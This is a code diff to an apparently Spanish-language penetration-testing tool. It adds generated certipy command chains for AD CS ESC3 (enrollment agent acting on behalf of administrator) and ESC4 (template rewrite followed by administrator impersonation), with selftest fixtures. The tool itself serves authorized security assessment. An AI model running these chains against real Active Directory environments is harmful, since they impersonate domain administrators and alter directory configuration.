@@ -161,7 +161,7 @@ from pathlib import Path
 
 # Versión de la herramienta. Fuente única: la usan --version, el banner y el pie
 # del informe HTML. Mantener en sincronía con CHANGELOG.md y el tag de git.
-__version__ = "2.19.2"
+__version__ = "2.20.0"
 
 # ───────────────────────── Colores ─────────────────────────
 if sys.stdout.isatty() and os.name == "posix" and not os.environ.get("NO_COLOR"):
@@ -14348,6 +14348,42 @@ def _creds_enum(res, nxc, np, ip, u, secret, is_hash, local_auth, is_dc, port, d
                             f"-dc-ip {ip}   # ESC13: la plantilla liga una issuance policy a un grupo AD (OID "
                             "msDS-OIDToGroupLink); el cert emitido concede ESA pertenencia al autenticar — mira el "
                             "OID/grupo exacto en la salida de 'certipy find' (paso MANUAL)")
+                    # G9: ESC3 — plantilla de AGENTE de inscripción (EKU Certificate Request Agent).
+                    # Flujo de DOS pasos que el 'certipy req' genérico de arriba NO cubre: 1) pides un
+                    # cert de agente con la plantilla ESC3; 2) con ESE .pfx pides un cert EN NOMBRE DE
+                    # otro (-on-behalf-of 'NETBIOS\administrator') contra una plantilla que admita agente
+                    # (p. ej. 'User'). Hace falta Enroll en AMBAS plantillas. -on-behalf-of usa el dominio
+                    # NetBIOS con contrabarra (se aproxima con la 1ª etiqueta DNS en mayúsculas; ajústalo
+                    # si el NetBIOS difiere). Sintaxis confirmada (certipy/hackingarticles), no asumida.
+                    if "ESC3" in escs:
+                        _nb = (domain.split(".")[0] or domain).upper()
+                        res["next"].append(
+                            f"certipy req -u {shlex.quote(u + '@' + domain)} {shown_sec} -ca {_ca0} -template {_tpl0} "
+                            f"-dc-ip {ip}   # ESC3 paso 1/2: pide el cert de AGENTE de inscripción (sale "
+                            f"{(u or 'user')}.pfx) (paso MANUAL)")
+                        res["next"].append(
+                            f"certipy req -u {shlex.quote(u + '@' + domain)} {shown_sec} -ca {_ca0} -template User "
+                            f"-on-behalf-of '{_nb}\\administrator' -pfx {shlex.quote((u or 'user'))}.pfx -dc-ip {ip}   "
+                            "# ESC3 paso 2/2: con el .pfx de agente pide un cert EN NOMBRE DE administrator (sale "
+                            f"administrator.pfx) → 'certipy auth -pfx administrator.pfx -dc-ip {ip}'. Necesitas Enroll "
+                            "en la plantilla ESC3 Y en la destino ('User'); ajusta NETBIOS si difiere (cadena MANUAL)")
+                    # G10: ESC4 — tienes derechos de ESCRITURA sobre la plantilla. certipy la REESCRIBE a
+                    # un estado tipo ESC1 ('-write-default-configuration') y luego se explota como ESC1.
+                    # OJO: esto MODIFICA la plantilla en AD (no es solo lectura) → paso activo, nunca se
+                    # ejecuta aquí. El flag del respaldo del config varía por versión ('-save-old' /
+                    # '-save-configuration') → consulta 'certipy template -h' y RESTAURA al terminar. El
+                    # 'certipy req' genérico de arriba NO lleva -upn para ESC4, por eso se detalla aquí.
+                    if "ESC4" in escs:
+                        res["next"].append(
+                            f"certipy template -u {shlex.quote(u + '@' + domain)} {shown_sec} -template {_tpl0} "
+                            f"-write-default-configuration -dc-ip {ip}   # ESC4 paso 1/2: REESCRIBE la plantilla a "
+                            "ESC1 (MODIFICA AD — respalda antes el config; el flag varía por versión: "
+                            "'certipy template -h') (paso MANUAL, activo)")
+                        res["next"].append(
+                            f"certipy req -u {shlex.quote(u + '@' + domain)} {shown_sec} -ca {_ca0} -template {_tpl0} "
+                            f"-upn administrator@{domain} -dc-ip {ip}   # ESC4 paso 2/2: ya es ESC1 → pide el cert "
+                            f"suplantando a administrator (sale administrator.pfx) → 'certipy auth -pfx "
+                            f"administrator.pfx -dc-ip {ip}'. RESTAURA la plantilla al acabar (cadena MANUAL)")
                     # ESC7 (+ G8 certsync): eres CA manager (ManageCA/ManageCertificates). Flujo
                     # multi-paso con 'certipy ca' (add-officer → habilitar SubCA → pedir → aprobar tu
                     # propia petición). Con la clave de la CA respaldada ('certipy ca -backup') puedes
@@ -21845,12 +21881,15 @@ def selftest():
     assert "Secret123" in _esc1_maq_next[0]   # la credencial del operador, en claro por defecto (--hide-secrets la enmascara)
     assert not any("TEMPLATE_DENIED" in n for n in _cfind["next"])   # el fixture SOLO-ESC1 de arriba no la dispara (sin MAQ)
 
-    # 2.10.0 G6/G7/G8: fixture multi-ESC (ESC7/ESC11/ESC13) → relay RPC (ESC11), issuance policy
-    # (ESC13), cadena CA-officer + backup/certsync (ESC7). Todo sugerencia MANUAL, nunca ejecutado.
+    # 2.10.0 G6/G7/G8 + 2.20.0 G9/G10: fixture multi-ESC (ESC3/ESC4/ESC7/ESC11/ESC13) → agente de
+    # inscripción on-behalf-of (ESC3), reescritura de plantilla a ESC1 (ESC4), relay RPC (ESC11),
+    # issuance policy (ESC13), cadena CA-officer + backup/certsync (ESC7). Todo sugerencia MANUAL,
+    # nunca ejecutado. SIN ESC1/ESC6 aquí: comprueba que el req genérico NO mete -upn y que, aun así,
+    # el paso 2/2 de ESC4 sí lo lleva por su cuenta (reescrita ya es ESC1).
     def _fake_ldap_multi_esc(cmd, timeout=None, quiet=False, **kw):
         if cmd[0] == "FAKE_CERTIPY":
             return 0, ("[*] Finding certificate templates\n"
-                       "[!] Vulnerable Certificate Templates: ESC7, ESC11, ESC13\n"
+                       "[!] Vulnerable Certificate Templates: ESC3, ESC4, ESC7, ESC11, ESC13\n"
                        "    Template Name                      : WebServer\n"
                        "[*] Found 1 Certificate Authority(s)\n"
                        "Certificate Authorities\n    0\n      CA Name  : corp-DC01-CA\n")
@@ -21871,6 +21910,20 @@ def selftest():
     assert any("ESC13" in n and "msDS-OIDToGroupLink" in n and "WebServer" in n for n in _mefind["next"])          # ESC13
     assert any("-add-officer" in n and "corp-DC01-CA" in n for n in _mefind["next"])                               # ESC7
     assert any("-backup" in n and "certsync" in n for n in _mefind["next"])                                        # ESC7 G8
+    # 2.20.0 G9: ESC3 — cadena de DOS pasos con -on-behalf-of (el 'certipy req' genérico NO la cubre)
+    assert any("ESC3 paso 1/2" in n for n in _mefind["next"])
+    _esc3_s2 = next(n for n in _mefind["next"] if "ESC3 paso 2/2" in n)
+    assert "-on-behalf-of 'INLANEFREIGHT\\administrator'" in _esc3_s2 and "-pfx wwhite.pfx" in _esc3_s2
+    assert "-template User" in _esc3_s2   # plantilla destino que admite agente
+    # 2.20.0 G10: ESC4 — reescribe la plantilla a ESC1 (write/activo) y LUEGO explota con -upn
+    assert any("ESC4 paso 1/2" in n and "-write-default-configuration" in n for n in _mefind["next"])
+    _esc4_s2 = next(n for n in _mefind["next"] if "ESC4 paso 2/2" in n)
+    assert "-upn administrator@inlanefreight.local" in _esc4_s2 and "WebServer" in _esc4_s2
+    # …y como NO hay ESC1/ESC6 en este fixture, el 'certipy req' genérico (el adjunto al hallazgo
+    # crítico) NO debe meter -upn: solo el paso 2/2 de ESC4 lo lleva, por su cuenta.
+    _adcs_key_me = next(t for s, t in _mefind["findings"] if s == "critica" and "plantilla(s) vulnerable" in t)
+    _gen_req = next(c for c in _mefind.get("_cmd_for", {}).get(_adcs_key_me, []) if "certipy req" in c)
+    assert "-upn" not in _gen_req, _gen_req
     assert not any("-oids" in n for n in _mefind["next"])   # NO se inventa un flag que certipy no tiene
     assert not any("TEMPLATE_DENIED" in n for n in _mefind["next"])   # sin ESC1 → la rama MAQ no dispara
 
